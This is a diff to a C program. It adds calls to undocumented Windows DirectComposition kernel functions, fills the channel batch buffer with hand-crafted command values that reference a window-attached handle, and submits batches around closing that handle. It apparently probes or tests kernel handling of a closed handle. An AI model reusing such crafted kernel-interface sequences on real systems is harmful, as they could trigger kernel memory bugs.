@@ -43,7 +43,22 @@ void start(void)
     if (!attach || !detach || attach(hwnd,0,NULL) || attach(hwnd,2,&lower) ||
         !attach(hwnd,0,&lower) || !lower || !attach(hwnd,1,&upper) || !upper || upper==lower)
         ExitProcess(15);
-    if (!CloseHandle(lower) || attach(hwnd,0,&lower) || lower ||
+    LONG (WINAPI *channel_create)(UINT *,UINT *,UINT **)=(void *)GetProcAddress(module,"NtDCompositionCreateChannel");
+    LONG (WINAPI *channel_destroy)(UINT)=(void *)GetProcAddress(module,"NtDCompositionDestroyChannel");
+    LONG (WINAPI *batch)(UINT,UINT,UINT *,BYTE *)=(void *)GetProcAddress(module,"NtDCompositionProcessChannelBatchBuffer");
+    UINT channel=0,size=4096,*buffer=NULL,count=0;
+    BYTE retry=0;
+    if (!channel_create || !channel_destroy || !batch || channel_create(&channel,&size,&buffer) ||
+        !buffer || size<24) ExitProcess(18);
+    buffer[0]=3; buffer[1]=1; buffer[2]=(UINT)(UINT_PTR)lower;
+    buffer[3]=0; buffer[4]=0xb4; buffer[5]=0;
+    if (!batch(channel,20,&count,&retry) || batch(channel,24,&count,&retry) || count!=1 ||
+        !batch(channel,24,&count,&retry) || !CloseHandle(lower)) ExitProcess(19);
+    buffer[1]=2;
+    if (!batch(channel,24,&count,&retry)) ExitProcess(20);
+    buffer[0]=4; buffer[1]=1;
+    if (batch(channel,8,&count,&retry) || channel_destroy(channel)) ExitProcess(21);
+    if (attach(hwnd,0,&lower) || lower ||
         !detach(hwnd,0) || detach(hwnd,0) || !attach(hwnd,0,&lower) ||
         !CloseHandle(lower) || !CloseHandle(upper) || !detach(hwnd,1)) ExitProcess(16);
     static struct sink_description desc={.size=sizeof(desc)};
